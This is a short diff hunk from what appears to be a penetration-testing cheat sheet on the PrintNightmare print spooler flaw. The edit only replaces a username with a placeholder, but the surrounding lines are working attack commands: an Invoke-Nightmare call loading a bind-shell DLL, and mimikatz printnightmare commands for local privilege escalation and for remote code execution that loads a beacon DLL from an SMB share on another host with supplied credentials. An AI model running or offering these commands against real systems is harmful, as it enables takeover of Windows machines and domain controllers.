@@ -118,7 +118,7 @@ Invoke-Nightmare -DLL "C:\absolute\path\to\your\bindshell.dll"
 
 ```powershell
 ## LPE
-misc::printnightmare /server:DC01 /library:C:\Users\user1\Documents\mimispool.dll
+misc::printnightmare /server:DC01 /library:C:\Users\<USER>\Documents\mimispool.dll
 ## RCE
 misc::printnightmare /server:CASTLE /library:\\10.0.2.12\smb\beacon.dll /authdomain:LAB /authuser:Username /authpassword:Password01 /try:50
 ```
